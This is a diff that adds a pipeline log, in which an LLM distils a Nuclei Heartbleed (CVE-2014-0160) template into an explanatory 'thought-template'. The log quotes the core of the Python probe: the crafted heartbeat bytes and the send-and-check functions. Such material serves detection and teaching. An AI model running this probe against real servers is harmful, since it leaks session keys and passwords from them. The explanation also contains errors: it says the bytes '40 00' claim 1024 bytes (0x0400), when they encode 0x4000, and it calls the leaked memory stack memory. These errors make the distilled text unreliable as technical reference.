@@ -1,0 +1,56 @@
+2026-08-07 17:39:34,914 - INFO     - Fetching content from URL using undetected-chromedriver: https://raw.githubusercontent.com/projectdiscovery/nuclei-templates/a5032b272e65250faf1161d46484fb9610fe89d9/code/cves/2014/CVE-2014-0160.yaml...
+2026-08-07 17:39:49,340 - INFO     - Found CVE ID(s): CVE-2014-0160
+2026-08-07 17:39:49,568 - INFO     - Requesting LLM to distill thought-template...
+2026-08-07 17:39:53,179 - INFO     - Distilled thought-template:
+### Vulnerability Class: Out-of-Bounds Read (Heartbleed) in OpenSSL (CVE-2014-0160, CWE-126)
+
+**Core Principle / Root Cause**: The vulnerability stems from a lack of bounds checking in the Handling of the TLS/DTLS Heartbeat Extension within OpenSSL. Specifically, the software accepts a user-supplied length field for the payload without verifying whether it matches the actual allocated length of the payload buffer. This allows an attacker to supply a small actual payload with a large claimed length, causing the server to read and return memory chunks outside the intended buffer boundaries.
+
+**Attack Pattern / Methodology**:
+- **TLS Handshake Initiation**: The attacker initiates a connection and sends a TLS `Client Hello` message to establish communication and negotiate cryptographic parameters.
+- **Malformed Heartbeat Request Construction**: The attacker constructs a custom TLS Heartbeat Request (`hb`) specifying a payload length field that is significantly larger than the actual provided payload bytes.
+- **Memory Leak & Eavesdropping**: The vulnerable server processes the request, reads memory based on the exaggerated length indicator, and echoes back the requested number of bytes—leaking sensitive stack memory (including session keys, passwords, and private data).
+
+**Detection / Verification Strategy**:
+- Establish a TCP socket connection to the target host and port (typically port 443 for TLS).
+- Transmit a valid TLS `Client Hello` record to progress the handshake state.
+- Send a malicious TLS Heartbeat message where the payload length parameter mismatches the actual data length provided.
+- Monitor the response for a TLS Heartbeat response (`typ == 24`) containing a payload larger than the sent request, indicating that uninitialized or adjacent memory has been leaked.
+
+**Concrete Example Analysis**:
+The provided Nuclei template contains a complete Python script designed to test for CVE-2014-0160. Below are the critical functions extracted from the script that handle the handshake, payload delivery, and vulnerability verification:
+
+```python
+      hb = h2bin('''
+      18 03 02 00 03
+      01 40 00
+      ''')
+
+      def recvmsg(s):
+          hdr = recvall(s, 5)
+          if hdr is None:
+              return None, None, None
+          typ, ver, ln = struct.unpack('>BHH', hdr)
+          pay = recvall(s, ln, 10)
+          if pay is None:
+              return None, None, None
+          return typ, ver, pay
+
+      def hit_hb(s):
+          s.send(hb)
+          while True:
+              typ, ver, pay = recvmsg(s)
+              if typ is None:
+                  return False
+              if typ == 24:  # Heartbeat response
+                  if len(pay) > 3:
+                      print('server is vulnerable')
+                      return True
+                  return False
+              if typ == 21:  # Server alert
+                  return False
+```
+
+- **`hb` Payload**: Represents the crafted heartbeat request. The bytes `01 40 00` indicate a payload length claim of 1024 bytes (`0x0400`), while the actual payload provided is minimal.
+- **`recvmsg` Function**: Unpacks the TLS record header to read the type, version, and length (`ln`), then reads the payload based on the untrusted length variable.
+- **`hit_hb` Function**: Sends the malformed heartbeat and checks if the returned message type is `24` (Heartbeat response) with a length greater than expected (`len(pay) > 3`), confirming that memory contents were successfully extracted from the server.
